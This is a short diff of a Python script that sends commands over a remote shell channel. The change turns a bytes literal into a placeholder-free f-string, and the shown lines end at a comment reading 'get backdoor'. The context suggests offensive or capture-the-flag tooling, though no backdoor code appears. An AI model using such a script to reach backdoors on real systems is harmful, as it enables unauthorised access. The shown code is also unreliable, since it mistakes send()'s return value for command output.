@@ -33,7 +33,7 @@ try:
     time.sleep(2)
 
     shell_channel.send(b"cd ../../bin\n")
-    working_directory = shell_channel.send(b"pwd\n")
+    working_directory = shell_channel.send(f"pwd\n")
     print(f"Working directory: {working_directory}")
 
     # get backdoor
